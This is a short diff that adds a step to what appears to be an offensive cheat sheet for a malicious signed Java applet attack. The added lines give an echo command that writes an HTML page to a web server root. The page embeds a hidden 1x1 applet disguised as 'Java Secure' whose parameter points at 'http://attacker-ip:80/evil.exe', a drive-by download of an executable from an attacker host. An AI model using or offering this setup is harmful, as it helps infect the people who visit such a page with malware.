@@ -24,3 +24,8 @@ Sign Java Applet
 
 Copy Java Applet to web server
 * `cp Java.class SignedJava.jar /var/www/html/`
+
+Create html file with embedded Java applet
+* `echo '<applet width="1" height="1" id="Java Secure" code="Java.class" 
+archive="SignedJava.jar"><param name="1"
+value="http://attacker-ip:80/evil.exe"></applet>' > /var/www/html/java.html`
